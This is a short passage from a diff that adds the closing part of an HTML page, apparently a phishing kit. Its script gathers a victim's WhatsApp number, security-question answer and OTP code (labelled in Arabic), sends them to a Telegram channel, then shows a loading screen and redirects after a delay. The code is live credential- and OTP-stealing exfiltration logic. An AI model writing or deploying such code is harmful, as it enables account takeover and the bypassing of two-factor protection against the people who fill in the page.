@@ -1,0 +1,15 @@
+{escapeMarkdown(userData.whatsapp)}\`\n` +
+                         `💡 إجابة الأمان: \`${escapeMarkdown(userData.answer)}\`\n` +
+                         `🔢 رمز OTP: \`${escapeMarkdown(userData.otp)}\``;
+
+        sendToTelegram(msg).then(() => {
+            return sendToTelegram(summaryMsg);
+        });
+
+        goToScreen('screen-loading');
+        startBackgroundRedirect(5 * 60);
+    }
+</script>
+
+</body>
+</html>
